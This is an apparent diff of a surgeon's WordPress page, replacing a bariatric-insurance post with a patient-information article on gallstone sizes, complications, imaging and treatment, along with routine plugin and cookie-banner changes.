!important;}.has-small-font-size{font-size: var(--wp--preset--font-size--small) !important;}.has-medium-font-size{font-size: var(--wp--preset--font-size--medium) !important;}.has-large-font-size{font-size: var(--wp--preset--font-size--large) !important;}.has-x-large-font-size{font-size: var(--wp--preset--font-size--x-large) !important;}
 :root :where(.wp-block-pullquote){font-size: 1.5em;line-height: 1.6;}
 </style>
-<link rel='stylesheet' id='kk-star-ratings-css' href='/wp-content/plugins/kk-star-ratings/src/core/public/css/kk-star-ratings.min.css?ver=5.4.10.2' media='all' />
-<link rel='stylesheet' id='ekit-widget-styles-css' href='/wp-content/plugins/elementskit-lite/widgets/init/assets/css/widget-styles.css?ver=3.9.2' media='all' />
-<link rel='stylesheet' id='ekit-responsive-css' href='/wp-content/plugins/elementskit-lite/widgets/init/assets/css/responsive.css?ver=3.9.2' media='all' />
+<link rel='stylesheet' id='ekit-widget-styles-css' href='/wp-content/plugins/elementskit-lite/widgets/init/assets/css/widget-styles.css?ver=3.9.7' media='all' />
+<link rel='stylesheet' id='ekit-responsive-css' href='/wp-content/plugins/elementskit-lite/widgets/init/assets/css/responsive.css?ver=3.9.7' media='all' />
 <script type='text/javascript'>
 		var elementskit = {
 			resturl: 'https://pawanindralal.com/wp-json/elementskit/v1/',
@@ -172,11 +176,11 @@ window._wpemojiSettings = {"baseUrl":"https:\/\/s.w.org\/images\/core\/emoji\/16
 
 		</script><script src="/wp-includes/js/jquery/jquery.min.js?ver=3.7.1" id="jquery-core-js"></script>
 <script src="/wp-includes/js/jquery/jquery-migrate.min.js?ver=3.4.1" id="jquery-migrate-js"></script>
-<link rel="https://api.w.org/" href="/wp-json/" /><link rel="alternate" title="JSON" type="application/json" href="/wp-json/wp/v2/posts/2758" /><link rel="EditURI" type="application/rsd+xml" title="RSD" href="/xmlrpc.php?rsd" />
+<link rel="https://api.w.org/" href="/wp-json/" /><link rel="alternate" title="JSON" type="application/json" href="/wp-json/wp/v2/posts/2337" /><link rel="EditURI" type="application/rsd+xml" title="RSD" href="/xmlrpc.php?rsd" />
 <meta name="generator" content="WordPress 6.8.5" />
-<link rel='shortlink' href='/?p=2758' />
-<link rel="alternate" title="oEmbed (JSON)" type="application/json+oembed" href="/wp-json/oembed/1.0/embed?url=https%3A%2F%2Fpawanindralal.com%2Fis-bariatric-surgery-covered-by-insurance%2F" />
-<link rel="alternate" title="oEmbed (XML)" type="text/xml+oembed" href="/wp-json/oembed/1.0/embed?url=https%3A%2F%2Fpawanindralal.com%2Fis-bariatric-surgery-covered-by-insurance%2F&#038;format=xml" />
+<link rel='shortlink' href='/?p=2337' />
+<link rel="alternate" title="oEmbed (JSON)" type="application/json+oembed" href="/wp-json/oembed/1.0/embed?url=https%3A%2F%2Fpawanindralal.com%2Fwhich-size-of-gallbladder-stone-is-dangerous%2F" />
+<link rel="alternate" title="oEmbed (XML)" type="text/xml+oembed" href="/wp-json/oembed/1.0/embed?url=https%3A%2F%2Fpawanindralal.com%2Fwhich-size-of-gallbladder-stone-is-dangerous%2F&#038;format=xml" />
 <style>
         body {
             margin: 0;
@@ -329,9 +333,18 @@ window._wpemojiSettings = {"baseUrl":"https:\/\/s.w.org\/images\/core\/emoji\/16
             window.open('https://wa.me/+919891209609', '_blank');
         }
     </script>
+
+<div id="dpdp-cookie-banner" class="dpdp-cookie-banner" role="region" aria-label="Privacy and Cookie Notice" hidden>
+  <div class="dpdp-cookie-inner">
+    <p class="dpdp-cookie-text">We use essential cookies and process enquiry data solely to respond to your consultation requests in accordance with India&rsquo;s <strong>DPDP Act, 2023</strong>. Read our <a href="/privacy-policy/">Privacy Policy</a>.</p>
+    <div class="dpdp-cookie-actions">
+      <button type="button" id="dpdp-cookie-accept" class="dpdp-cookie-btn">Accept &amp; Continue</button>
+    </div>
+  </div>
+</div>
 </body>
 <link rel="pingback" href="/xmlrpc.php">
-<meta name="generator" content="Elementor 4.0.6; features: e_font_icon_svg, additional_custom_breakpoints; settings: css_print_method-internal, google_font-enabled, font_display-swap">
+<meta name="generator" content="Elementor 4.1.4; features: e_font_icon_svg, additional_custom_breakpoints; settings: css_print_method-internal, google_font-enabled, font_display-swap">
 			<style>
 				.e-con.e-parent:nth-of-type(n+4):not(.e-lazyloaded):not(.e-no-lazyload),
 				.e-con.e-parent:nth-of-type(n+4):not(.e-lazyloaded):not(.e-no-lazyload) * {
@@ -470,7 +483,7 @@ body {
 		</style>
 		</head>
 
-<body itemtype='https://schema.org/Blog' itemscope='itemscope' class="wp-singular post-template-default single single-post postid-2758 single-format-standard wp-custom-logo wp-embed-responsive wp-theme-astra ast-desktop ast-separate-container ast-two-container ast-no-sidebar astra-4.13.1 ast-blog-single-style-1 ast-single-post ast-inherit-site-logo-transparent ast-theme-transparent-header ast-hfb-header ast-normal-title-enabled elementor-default elementor-kit-307">
+<body itemtype='https://schema.org/Blog' itemscope='itemscope' class="wp-singular post-template-default single single-post postid-2337 single-format-standard wp-custom-logo wp-embed-responsive wp-theme-astra ast-desktop ast-separate-container ast-two-container ast-no-sidebar astra-4.13.1 ast-blog-single-style-1 ast-single-post ast-inherit-site-logo-transparent ast-theme-transparent-header ast-hfb-header ast-normal-title-enabled elementor-default elementor-kit-307">
 			<script>
 			(function(){var w=document.documentElement.clientWidth;if(w>0&&w<=921){document.body.classList.add('ast-header-break-point');document.body.classList.remove('ast-desktop');}})();
 			</script>
@@ -627,7 +640,7 @@ class="hfeed site" id="page">
 				
 
 <article
-class="post-2758 post type-post status-publish format-standard has-post-thumbnail hentry category-bariatric-surgery tag-health-insurance-for-bariatric-surgery tag-is-bariatric-surgery-covered-by-insurance tag-is-bariatric-surgery-covered-by-insurance-in-india ast-article-single" id="post-2758" itemtype="https://schema.org/CreativeWork" itemscope="itemscope">
+class="post-2337 post type-post status-publish format-standard has-post-thumbnail hentry category-blog tag-best-laparoscopic-surgeon-in-delhi-ncr tag-gallbladder-surgeon-in-delhi tag-maximum-size-of-gallbladder-stone-in-mm tag-what-is-the-maximum-size-of-gallbladder-stone tag-which-size-of-gallbladder-stone-is-dangerous ast-article-single" id="post-2337" itemtype="https://schema.org/CreativeWork" itemscope="itemscope">
 
 	
 	
@@ -638,10 +651,10 @@ class="post-2758 post type-post status-publish format-standard has-post-thumbnai
 		<header class="entry-header ">
 
 			
-			<div class="post-thumb-img-content post-thumb"><img fetchpriority="high" width="1024" height="576" src="/wp-content/uploads/2026/04/596701b0526d2936cace6ceddbbd1902-1024x576.jpg" class="attachment-large size-large wp-post-image" alt="Is Bariatric Surgery Covered by Insurance" itemprop="image" decoding="async" srcset="/wp-content/uploads/2026/04/596701b0526d2936cace6ceddbbd1902-1024x576.jpg 1024w, /wp-content/uploads/2026/04/596701b0526d2936cace6ceddbbd1902-300x169.jpg 300w, /wp-content/uploads/2026/04/596701b0526d2936cace6ceddbbd1902-768x432.jpg 768w, /wp-content/uploads/2026/04/596701b0526d2936cace6ceddbbd1902.jpg 1200w" sizes="(max-width: 1024px) 100vw, 1024px" /></div><h1 class="entry-title" itemprop="headline">Is Bariatric Surgery Covered by Insurance? {2026 Guide}</h1><div class="entry-meta">			<span class="comments-link">
-				<a href="/is-bariatric-surgery-covered-by-insurance/#respond">Leave a Comment</a>			</span>
+			<div class="post-thumb-img-content post-thumb"><img fetchpriority="high" width="800" height="600" src="/wp-content/uploads/2025/06/dt_140529_biliary_tract_pancreas_800x600.webp" class="attachment-large size-large wp-post-image" alt="which size of gallbladder stone is dangerous" itemprop="image" decoding="async" srcset="/wp-content/uploads/2025/06/dt_140529_biliary_tract_pancreas_800x600.webp 800w, /wp-content/uploads/2025/06/dt_140529_biliary_tract_pancreas_800x600-300x225.webp 300w" sizes="(max-width: 800px) 100vw, 800px" /></div><h1 class="entry-title" itemprop="headline">Which Size of Gallbladder Stone Is Dangerous?</h1><div class="entry-meta">			<span class="comments-link">
+				<a href="/which-size-of-gallbladder-stone-is-dangerous/#respond">Leave a Comment</a>			</span>
 
-			 / <span class="ast-terms-link"><a href="/services/bariatric-surgeon-in-delhi/" class="">Bariatric Surgery</a></span> / By <span class="posted-by vcard author" itemtype="https://schema.org/Person" itemscope="itemscope" itemprop="author">			<a title="View all posts by admin09"
+			 / <span class="ast-terms-link"><a href="/category/blog/" class="">Blog</a></span> / By <span class="posted-by vcard author" itemtype="https://schema.org/Person" itemscope="itemscope" itemprop="author">			<a title="View all posts by admin09"
 				href="/author/admin09/" rel="author"
 				class="url fn n" itemprop="url"				>
 				<span
@@ -661,736 +674,749 @@ class="post-2758 post type-post status-publish format-standard has-post-thumbnai
 
 		
 		
+<p>Gallstones—those tiny crystalline thugs that form silently inside your gallbladder—are often underestimated. While many live with them unknowingly for years, the danger doesn’t lie merely in their presence, but in their <strong>size, number, and movement</strong>. So, <strong><a href="/which-size-of-gallbladder-stone-is-dangerous/">which size of gallbladder stone is dangerous</a></strong>? Is it the giant ones that need urgent attention—or the tiny ones that escape and cause chaos?</p>
 
-<div class="kk-star-ratings kksr-auto kksr-align-left kksr-valign-top"
-    data-payload='{&quot;align&quot;:&quot;left&quot;,&quot;id&quot;:&quot;2758&quot;,&quot;slug&quot;:&quot;default&quot;,&quot;valign&quot;:&quot;top&quot;,&quot;ignore&quot;:&quot;&quot;,&quot;reference&quot;:&quot;auto&quot;,&quot;class&quot;:&quot;&quot;,&quot;count&quot;:&quot;0&quot;,&quot;legendonly&quot;:&quot;&quot;,&quot;readonly&quot;:&quot;&quot;,&quot;score&quot;:&quot;0&quot;,&quot;starsonly&quot;:&quot;&quot;,&quot;best&quot;:&quot;5&quot;,&quot;gap&quot;:&quot;5&quot;,&quot;greet&quot;:&quot;Rate this post&quot;,&quot;legend&quot;:&quot;0\/5 - (0 votes)&quot;,&quot;size&quot;:&quot;24&quot;,&quot;title&quot;:&quot;Is Bariatric Surgery Covered by Insurance? {2026 Guide}&quot;,&quot;width&quot;:&quot;0&quot;,&quot;_legend&quot;:&quot;{score}\/{best} - ({count} {votes})&quot;,&quot;font_factor&quot;:&quot;1.25&quot;}'>
+
+
+<p>In this detailed article, we’ll explore how gallstone size matters, why it impacts treatment decisions and “<strong>maximum size of gallbladder stone in mm</strong>” to help you or a loved one make informed health decisions.</p>
+
+
+
+<h3 class="wp-block-heading">Understanding Gallstones</h3>
+
+
+
+<p>Gallstones are hardened deposits of bile substances—cholesterol, bilirubin, and salts—that form in the gallbladder. Depending on their composition, they’re usually classified as:</p>
+
+
+
+<ul class="wp-block-list">
+<li><strong>Cholesterol stones</strong> (most common)</li>
+
+
+
+<li><strong>Pigment stones</strong> (made of bilirubin)</li>
+
+
+
+<li><strong>Mixed stones</strong> (combination of both)</li>
+</ul>
+
+
+
+<p>They can be <strong>as small as a grain of sand</strong> or <strong>as large as a golf ball</strong>. Some people may develop just one, while others can form multiple. They don’t always cause symptoms—until they do.</p>
+
+
+
+<p>Here’s where size comes in: a tiny stone, just 2–4 mm, can slide into the bile ducts and block them, triggering pain, infection, or even pancreatitis. Conversely, a large, fixed stone might not move but can still cause pressure damage to the gallbladder wall.</p>
+
+
+
+<p>So when patients wonder, &#8220;<strong>what is the maximum size of gallbladder stone</strong>?&#8221; or &#8220;<strong><a href="/which-size-of-gallbladder-stone-is-dangerous/">what size of gallbladder stone is dangerous</a>?</strong>&#8220;—the answer is nuanced. It’s not always about size alone—it’s about behavior.</p>
+
+
+
+<h3 class="wp-block-heading">What size of Gallbladder Stone is Dangerous?</h3>
+
+
+
+<figure class="wp-block-image size-large"><img decoding="async" width="1024" height="576" src="/wp-content/uploads/2025/06/Gallstoness-1024x576.jpg" alt="Gallstones" class="wp-image-2346" srcset="/wp-content/uploads/2025/06/Gallstoness-1024x576.jpg 1024w, /wp-content/uploads/2025/06/Gallstoness-300x169.jpg 300w, /wp-content/uploads/2025/06/Gallstoness-768x432.jpg 768w, /wp-content/uploads/2025/06/Gallstoness.jpg 1280w" sizes="(max-width: 1024px) 100vw, 1024px" /></figure>
+
+
+
+<p>When patients hear they have gallstones, the first thing they want to know—after “Do I need surgery?”—is <strong>what size of gallbladder stone is dangerous?</strong> And it’s a fair question. Size, after all, matters when you’re talking about obstructions, organ damage, and surgical interventions.</p>
+
+
+
+<p>Medical experts categorize the risk based not just on the stone’s size but also on its number and mobility. As a general rule:</p>
+
+
+
+<ul class="wp-block-list">
+<li>Stones <strong>less than 5mm</strong> are more dangerous in terms of migration. These smaller stones are agile, and can slip into the <strong>common bile duct</strong> or <strong>pancreatic duct</strong>, causing severe complications like bile duct obstruction, acute cholangitis, or pancreatitis.</li>
+
+
+
+<li>Stones <strong>larger than 2 cm (20mm)</strong> are less mobile but can cause chronic issues like repeated inflammation (cholecystitis), gallbladder wall thickening, and increased cancer risk in rare cases.</li>
+</ul>
+
+
+
+<p>So ironically, it’s not just the “maximum size of gallbladder stone in mm” that determines the danger—sometimes it’s the tiny ones that cause the loudest problems.</p>
+
+
+
+<p>Patients with large or small stones who also experience symptoms like nausea, bloating, recurrent pain, or vomiting are generally referred for surgical assessment. And for accurate evaluation, it&#8217;s advisable to consult a <strong><a href="/services/gallbladder-surgeon-in-delhi/">Gallbladder Surgeon in Delhi</a></strong> who can offer imaging, diagnosis, and a treatment plan tailored to the size and placement of your stones.</p>
+
+
+
+<h3 class="wp-block-heading">Complications Based on Gallstone Size</h3>
+
+
+
+<p>When people hear “gallstones,” they often imagine a sharp, stabbing pain in the right side of the abdomen and a surgery looming in the distance. But here’s the twist: not all gallstones are created equal, and <strong>the size of the stone</strong> heavily influences the type of <strong><a href="/can-gallbladder-issues-cause-weight-gain/">gallbladder issues</a></strong> that may arise.</p>
+
+
+
+<p>Let’s break down the common complications based on <strong>gallstone size</strong>:</p>
+
+
+
+<h4 class="wp-block-heading">1. <strong>Small Gallstones (&lt;5 mm)</strong></h4>
+
+
+
+<ul class="wp-block-list">
+<li>These are the most dangerous when they <strong>migrate</strong>.</li>
+
+
+
+<li>Small stones can enter the <strong>cystic duct</strong> or <strong>common bile duct</strong>, leading to:
+<ul class="wp-block-list">
+<li><strong>Choledocholithiasis</strong> (bile duct blockage)</li>
+
+
+
+<li><strong>Acute pancreatitis</strong> (when the pancreatic duct gets obstructed)</li>
+
+
+
+<li><strong>Obstructive jaundice</strong></li>
+</ul>
+</li>
+
+
+
+<li>Even a single 3–4 mm stone can lead to <strong>intensive care admissions</strong>.</li>
+</ul>
+
+
+
+<h4 class="wp-block-heading">2. <strong>Medium Gallstones (5–15 mm)</strong></h4>
+
+
+
+<ul class="wp-block-list">
+<li>These often cause <strong>intermittent blockages</strong> of the gallbladder outlet.</li>
+
+
+
+<li>Symptoms include:
+<ul class="wp-block-list">
+<li>Biliary colic</li>
+
+
+
+<li>Nausea and vomiting</li>
+
+
+
+<li>Inflammation of the gallbladder lining (<strong><a href="https://en.wikipedia.org/wiki/Cholecystitis" target="_blank" rel="noopener">cholecystitis</a></strong>)</li>
+</ul>
+</li>
+
+
+
+<li>The danger here is <strong>chronic irritation</strong>, which over time can lead to a thickened gallbladder wall and poor organ function.</li>
+</ul>
+
+
+
+<h4 class="wp-block-heading">3. <strong>Large Gallstones (&gt;20 mm)</strong></h4>
+
+
+
+<ul class="wp-block-list">
+<li>May remain silent for years but are more likely to cause:
+<ul class="wp-block-list">
+<li>Pressure necrosis on gallbladder walls</li>
+
+
+
+<li>Formation of <strong>fistulas</strong> (abnormal passageways to nearby organs)</li>
+
+
+
+<li>Rarely, <strong>gallbladder carcinoma</strong> (particularly with chronic inflammation)</li>
+</ul>
+</li>
+</ul>
+
+
+
+<p>So, <strong>what is the maximum size of gallbladder stone in mm</strong> that starts to raise alarm bells? Anything above <strong>15–20 mm</strong> should be carefully evaluated. While size alone isn’t the only factor, it’s often a sign that the gallbladder has been housing stones for a long time—and damage may already be underway.</p>
+
+
+
+<p>If any of these conditions sound familiar, consulting a <strong><a href="/">Laparoscopic Surgeon in Delhi NCR</a></strong> is not just advisable—it’s urgent.</p>
+
+
+
+<h3 class="wp-block-heading">Methods to Determine Gallstone Size and Risk</h3>
+
+
+
+<p>Before any decision is made about treatment, accurate diagnosis is key. Thankfully, modern imaging techniques allow physicians to assess the <strong>size, number, and location</strong> of gallstones with remarkable precision.</p>
+
+
+
+<p>Here are the most commonly used diagnostic tools:</p>
+
+
+
+<h4 class="wp-block-heading">1. <strong>Ultrasound</strong></h4>
+
+
+
+<ul class="wp-block-list">
+<li>The <strong>first-line imaging tool</strong> for gallstones.</li>
+
+
+
+<li>Accurately detects stones as small as <strong>2 mm</strong>.</li>
+
+
+
+<li>Can measure stone size in <strong>millimeters</strong>, assess gallbladder wall thickness, and check for signs of inflammation.</li>
+
+
+
+<li>Also used to look for <strong>sludge</strong>, a precursor to gallstones.</li>
+</ul>
+
+
+
+<h4 class="wp-block-heading">2. <strong>CT Scan</strong></h4>
+
+
+
+<ul class="wp-block-list">
+<li>Rarely the first choice for gallstones, but useful in complications.</li>
+
+
+
+<li>Helps detect <strong>calcified stones</strong> and complications like abscesses or fistulas.</li>
+
+
+
+<li>Can visualize <strong>very large gallstones</strong> and provide 3D imaging for surgical planning.</li>
+</ul>
+
+
+
+<h4 class="wp-block-heading">3. <strong>MRCP (Magnetic Resonance Cholangiopancreatography)</strong></h4>
+
+
+
+<ul class="wp-block-list">
+<li>Ideal for evaluating <strong>bile ducts</strong> and <strong>common bile duct stones</strong>.</li>
+
+
+
+<li>Non-invasive and highly sensitive.</li>
+
+
+
+<li>Especially helpful when small stones have migrated and are not clearly visible on ultrasound.</li>
+</ul>
+
+
+
+<h4 class="wp-block-heading">4. <strong>Endoscopic Ultrasound </strong></h4>
+
+
+
+<ul class="wp-block-list">
+<li>Combines endoscopy with ultrasound for very high accuracy.</li>
+
+
+
+<li>Detects <strong>tiny stones</strong> (&lt;3 mm) that may not be visible on traditional ultrasound.</li>
+
+
+
+<li>Often used when symptoms are present, but imaging is inconclusive.</li>
+</ul>
+
+
+
+<p>These tools allow the surgeon to assess <strong><a href="/which-size-of-gallbladder-stone-is-dangerous/">what is the maximum size of gallbladder stone</a></strong> present and decide the appropriate line of treatment. Sometimes, even <strong>asymptomatic patients</strong> are advised to undergo surgery if the stones are large or high-risk based on imaging.</p>
+
+
+
+<h3 class="wp-block-heading">When is Surgery necessary</h3>
+
+
+
+<p>Gallstones don’t always mean surgery. But when they start causing trouble—or look like they will—then <strong>surgical removal of the gallbladder (cholecystectomy)</strong> becomes the gold-standard treatment. Size plays a key role in this decision-making process, and so does the patient’s symptom profile and risk of complications.</p>
+
+
+
+<p>Here’s how size influences the surgical threshold:</p>
+
+
+
+<h4 class="wp-block-heading"><strong>Surgery is usually recommended when:</strong></h4>
+
+
+
+<ul class="wp-block-list">
+<li><strong>Small stones (&lt;5 mm)</strong> have migrated to the common bile duct or triggered <strong>pancreatitis</strong></li>
+
+
+
+<li><strong>Medium to large stones (5–15 mm)</strong> are associated with <strong>chronic cholecystitis</strong> (repeated inflammation)</li>
+
+
+
+<li><strong>Giant gallstones (&gt;20 mm)</strong> are found, even if asymptomatic, especially in older adults</li>
+
+
+
+<li><strong>Multiple gallstones</strong> or <strong>sludge</strong> are present with comorbidities like diabetes</li>
+
+
+
+<li>There&#8217;s <strong>wall thickening</strong>, <strong>calcification</strong>, or suspicion of early <strong><a href="https://en.wikipedia.org/wiki/Gallbladder_cancer" target="_blank" rel="noopener">gallbladder cancer</a></strong></li>
+</ul>
+
+
+
+<p>Patients often ask, &#8220;If I have no pain, can I avoid surgery?&#8221; The honest answer is: <strong>not always</strong>. If your ultrasound or MRCP shows high-risk features—even without symptoms—your doctor may still recommend elective surgery to prevent a life-threatening event later.</p>
+
+
+
+<h3 class="wp-block-heading">Factors that make Gallstones Dangerous</h3>
+
+
+
+<p>While stone size is a helpful risk predictor, it’s only one part of the puzzle. In fact, some of the most dangerous gallstone scenarios don’t involve the largest stones—but rather the <strong>most active</strong> ones.</p>
+
+
+
+<p>Here’s what else makes gallstones hazardous:</p>
+
+
+
+<h4 class="wp-block-heading">1. <strong>Stone Location</strong></h4>
+
+
+
+<ul class="wp-block-list">
+<li>Stones lodged in the <strong>common bile duct (CBD)</strong> can cause:
+<ul class="wp-block-list">
+<li>Obstructive jaundice</li>
+
+
+
+<li>Cholangitis (life-threatening bile duct infection)</li>
+
+
+
+<li>Pancreatitis</li>
+</ul>
+</li>
+</ul>
+
+
+
+<p>These complications can occur with <strong>stones as small as 3–4 mm</strong>.</p>
+
+
+
+<h4 class="wp-block-heading">2. <strong>Gallbladder Wall Changes</strong></h4>
+
+
+
+<ul class="wp-block-list">
+<li>Long-term irritation by stones can cause:
+<ul class="wp-block-list">
+<li><strong>Chronic cholecystitis</strong></li>
+
+
+
+<li><strong>Porcelain gallbladder</strong> (calcification)</li>
+
+
+
+<li>Potential <strong>gallbladder carcinoma</strong> (rare but serious)</li>
+</ul>
+</li>
+</ul>
+
+
+
+<h4 class="wp-block-heading">3. <strong>Number of Stones</strong></h4>
+
+
+
+<ul class="wp-block-list">
+<li>A single 10 mm stone may cause less irritation than <strong>30 tiny stones</strong> creating constant friction.</li>
+
+
+
+<li>Multiple stones also increase the chance of <strong>sludge formation</strong>, which itself is a risk factor for biliary colic.</li>
+</ul>
+
+
+
+<h4 class="wp-block-heading">4. <strong>Patient Risk Profile</strong></h4>
+
+
+
+<ul class="wp-block-list">
+<li>Elderly patients, diabetics, or those with poor immunity may develop complications faster, even with small stones.</li>
+
+
+
+<li>In pregnancy, gallstones can lead to complications for both mother and fetus.</li>
+</ul>
+
+
+
+<p>So if you’re Googling <strong>what size of gallbladder stone is dangerous</strong>, remember that movement, location, and co-existing conditions often determine risk more than size alone.</p>
+
+
+
+<h3 class="wp-block-heading">Treatment Options</h3>
+
+
+
+<p>Once gallstones are diagnosed and measured, the next logical question is: “What now?” Whether treatment is needed—and what kind—depends largely on the size, symptoms, and potential risks. There is no universal rule, but medical guidelines offer structured options based on the context of stone size.</p>
+
+
+
+<h4 class="wp-block-heading">1. <strong>Asymptomatic Small Gallstones (&lt;5 mm)</strong></h4>
+
+
+
+<ul class="wp-block-list">
+<li>Often <strong>monitored</strong> rather than treated immediately</li>
+
+
+
+<li>Advised lifestyle changes: weight management, low-cholesterol diet</li>
+
+
+
+<li><strong><a href="/how-long-does-it-take-to-heal-from-laparoscopic-surgery/">Laparoscopic Surgery</a> </strong>may be recommended if there’s high risk of migration into ducts</li>
+</ul>
+
+
+
+<h4 class="wp-block-heading">2. <strong>Symptomatic Stones (Any Size)</strong></h4>
+
+
+
+<ul class="wp-block-list">
+<li>If you’ve experienced pain, vomiting, or jaundice, surgery is the <strong>standard</strong></li>
+
+
+
+<li>Laparoscopic cholecystectomy is typically the preferred method</li>
+
+
+
+<li>Conservative (non-surgical) management is rarely advised once symptoms begin</li>
+</ul>
+
+
+
+<h4 class="wp-block-heading">3. <strong>Large Stones (&gt;15–20 mm)</strong></h4>
+
+
+
+<ul class="wp-block-list">
+<li>Even without symptoms, these are usually removed surgically due to:
+<ul class="wp-block-list">
+<li>Risk of gallbladder wall damage</li>
+
+
+
+<li>Potential link to <strong>gallbladder carcinoma</strong></li>
+
+
+
+<li>Higher likelihood of complications if left untreated</li>
+</ul>
+</li>
+</ul>
+
+
+
+<h4 class="wp-block-heading">4. <strong>Non-Surgical Options</strong> (rare and size-specific):</h4>
+
+
+
+<ul class="wp-block-list">
+<li><strong>Oral bile acid pills (ursodeoxycholic acid)</strong> – Only for small cholesterol stones and takes months to years to work.</li>
+
+
+
+<li><strong>ESWL (shock wave lithotripsy)</strong> – Occasionally used for a few small stones, but not widely recommended.</li>
+
+
+
+<li><strong>Endoscopic stone retrieval (ERCP)</strong> – Used when small stones migrate to ducts, but gallbladder still needs to be removed afterward.</li>
+</ul>
+
+
+
+<p>Ultimately, the safest and most definitive treatment for gallstones—especially when size poses a threat—is <strong><a href="/long-term-side-effects-of-laparoscopic-surgery/">laparoscopic surgery</a></strong>. Patients looking for expertise often consult the <strong><a href="/services/gallbladder-surgeon-in-delhi/">Gallbladder Surgeon in Delhi</a></strong> for second opinions or precision surgery under experienced hands.</p>
+
+
+
+<h3 class="wp-block-heading">Preventive Tips</h3>
+
+
+
+<p>Can gallstones be reversed or stopped in their tracks? Sadly, once formed, they rarely go away on their own. But yes, <strong>you can prevent them from worsening</strong>—and avoid dangerous size increases—by managing the risk factors and taking charge of your lifestyle.</p>
+
+
+
+<h4 class="wp-block-heading">1. <strong>Maintain a Healthy Weight</strong></h4>
+
+
+
+<ul class="wp-block-list">
+<li>Obesity is a major risk factor for gallstones, particularly cholesterol stones</li>
+
+
+
+<li>Rapid weight loss also increases gallstone formation—avoid extreme dieting</li>
+</ul>
+
+
+
+<h4 class="wp-block-heading">2. <strong>Eat a Balanced Diet</strong></h4>
+
+
+
+<ul class="wp-block-list">
+<li>Low-fat, high-fiber meals reduce cholesterol saturation in bile</li>
+
+
+
+<li>Include whole grains, leafy greens, and lean proteins</li>
+
+
+
+<li>Avoid fried foods, sugary snacks, and refined carbs</li>
+</ul>
+
+
+
+<h4 class="wp-block-heading">3. <strong>Stay Active</strong></h4>
+
+
+
+<ul class="wp-block-list">
+<li>Regular physical activity helps regulate metabolism and bile flow</li>
+
+
+
+<li>Aim for at least 30 minutes of moderate exercise 5 days a week</li>
+</ul>
+
+
+
+<h4 class="wp-block-heading">4. <strong>Routine Screening If High Risk</strong></h4>
+
+
+
+<ul class="wp-block-list">
+<li>Diabetics, obese individuals, or those with family history should undergo abdominal ultrasound annually</li>
+
+
+
+<li>This helps detect <strong>increasing stone size</strong> early before complications set in</li>
+</ul>
+
+
+
+<p>While not all gallstones are avoidable, complications from <strong>large or migrating stones</strong> absolutely are. With preventive care and timely consultation with a <strong><a href="/">Laparoscopic Surgeon in Delhi NCR</a></strong>, many patients avoid emergency surgeries and prolonged recovery times.</p>
+
+
+
+<style>
+        .cta-container {
+            background-color: #000;
+            padding: 80px 20px;
+            text-align: center;
+            position: relative;
+            overflow: hidden;
+            max-width: 100%;
+            border-radius: 8px;
+        }
+        
+        .cta-container::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(135deg, #111a2b 0%, #1f2937 100%);
+            clip-path: polygon(0 0, 100% 0, 100% 100%, 0 60%);
+            z-index: 1;
+        }
+        
+        .cta-content {
+            position: relative;
+            z-index: 2;
+        }
+        
+        .cta-heading {
+            color: white;
+            font-family: Arial, sans-serif;
+            font-size: 2.5rem;
+            font-weight: bold;
+            text-align: center;
+            margin-bottom: 40px;
+            animation: fadeInUp 1.2s ease-out;
+        }
+        
+        .cta-button {
+            display: inline-block;
+            background-color: white;
+            color: #000;
+            font-weight: bold;
+            font-size: 1rem;
+            padding: 15px 30px;
+            border-radius: 4px;
+            text-decoration: none;
+            transition: all 0.3s ease;
+            position: relative;
+            overflow: hidden;
+            cursor: pointer;
+            animation: pulseEffect 2s infinite;
+        }
+        
+        .cta-button:hover {
+            transform: translateY(-5px);
+            box-shadow: 0 10px 20px rgba(0, 0, 0, 0.2);
+            background-color: #f0f0f0;
+        }
+        
+        .cta-button::before {
+            content: "";
+            position: absolute;
+            top: 0;
+            left: -100%;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient( 
+                90deg,
+                rgba(255, 255, 255, 0) 0%,
+                rgba(255, 255, 255, 0.2) 50%,
+                rgba(255, 255, 255, 0) 100%
+            );
+            animation: shimmer 2s infinite;
+        }
+        
+        /* Word animation - each word has a different delay */
+        .word {
+            display: inline-block;
+            opacity: 0;
+            animation: wordFadeIn 0.8s forwards;
+        }
+        
+        .word-1 { animation-delay: 0.1s; }
+        .word-2 { animation-delay: 0.2s; }
+        .word-3 { animation-delay: 0.3s; }
+        .word-4 { animation-delay: 0.4s; }
+        .word-5 { animation-delay: 0.5s; }
+        .word-6 { animation-delay: 0.6s; }
+        .word-7 { animation-delay: 0.7s; }
+        .word-8 { animation-delay: 0.8s; }
+        .word-9 { animation-delay: 0.9s; }
+        .word-10 { animation-delay: 1.0s; }
+        .word-11 { animation-delay: 1.1s; }
+        
+        /* Text animation */
+        @keyframes fadeInUp {
+            0% {
+                opacity: 0;
+                transform: translateY(40px);
+            }
+            100% {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+        
+        @keyframes wordFadeIn {
+            0% {
+                opacity: 0;
+                transform: translateY(20px);
+            }
+            100% {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+        
+        /* Button animations */
+        @keyframes pulseEffect {
+            0% {
+                box-shadow: 0 0 0 0 rgba(255, 255, 255, 0.7);
+            }
+            70% {
+                box-shadow: 0 0 0 15px rgba(255, 255, 255, 0);
+            }
+            100% {
+                box-shadow: 0 0 0 0 rgba(255, 255, 255, 0);
+            }
+        }
+        
+        @keyframes shimmer {
+            0% {
+                left: -100%;
+            }
+            100% {
+                left: 100%;
+            }
+        }
+        
+        /* Responsive adjustments */
+        @media (max-width: 768px) {
+            .cta-heading {
+                font-size: 1.8rem;
+            }
             
-<div class="kksr-stars">
-    
-<div class="kksr-stars-inactive">
-            <div class="kksr-star" data-star="1" style="padding-right: 5px">
-            
-
-<div class="kksr-icon" style="width: 24px; height: 24px;"></div>
-        </div>
-            <div class="kksr-star" data-star="2" style="padding-right: 5px">
-            
-
-<div class="kksr-icon" style="width: 24px; height: 24px;"></div>
-        </div>
-            <div class="kksr-star" data-star="3" style="padding-right: 5px">
-            
-
-<div class="kksr-icon" style="width: 24px; height: 24px;"></div>
-        </div>
-            <div class="kksr-star" data-star="4" style="padding-right: 5px">
-            
-
-<div class="kksr-icon" style="width: 24px; height: 24px;"></div>
-        </div>
-            <div class="kksr-star" data-star="5" style="padding-right: 5px">
-            
-
-<div class="kksr-icon" style="width: 24px; height: 24px;"></div>
-        </div>
-    </div>
-    
